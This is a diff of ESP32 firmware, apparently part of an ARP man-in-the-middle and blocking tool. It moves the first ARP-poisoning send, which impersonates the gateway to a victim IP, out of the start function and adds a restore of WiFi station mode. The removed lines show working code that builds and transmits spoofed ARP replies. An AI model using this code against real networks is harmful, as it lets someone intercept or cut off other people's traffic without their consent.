@@ -513,7 +513,16 @@ void arp_block_start(const ArpMitmConfig& cfg) {
     if (block_active) arp_block_stop();
 
     memcpy(&block_cfg, &cfg, sizeof(block_cfg));
-    WiFi.macAddress(mitm_src_mac);  // src MAC zaten global, yenile
+
+    // WiFi STA aktif değilse restore et (STOP MITM sonrası OFF olabilir)
+    wifi_mode_t cur_mode;
+    esp_wifi_get_mode(&cur_mode);
+    if (cur_mode == WIFI_MODE_NULL || cur_mode == WIFI_MODE_AP) {
+        WiFi.mode(WIFI_STA);
+        delay(150);
+    }
+
+    WiFi.macAddress(mitm_src_mac);
 
     block_last_arp_ms = 0;
     block_active = true;
@@ -521,17 +530,8 @@ void arp_block_start(const ArpMitmConfig& cfg) {
     Serial.printf("[BLOCK] Started. Victim: %d.%d.%d.%d\n",
         cfg.victim_ip[0], cfg.victim_ip[1], cfg.victim_ip[2], cfg.victim_ip[3]);
 
-    // İlk ARP zehirleme paketini hemen gönder
-    uint8_t frame[FRAME_LEN];
-    build_arp_reply(frame,
-                    mitm_src_mac,        block_cfg.gateway_ip,
-                    block_cfg.victim_mac, block_cfg.victim_ip);
-    esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
-
-    build_arp_reply(frame,
-                    mitm_src_mac,         block_cfg.victim_ip,
-                    block_cfg.gateway_mac, block_cfg.gateway_ip);
-    esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+    // İlk paketi loop gönderir (1.5s içinde) — burada göndermeye çalışma,
+    // WiFi state henüz stabil olmayabilir → crash riski var.
 }
 
 void arp_block_stop(void) {
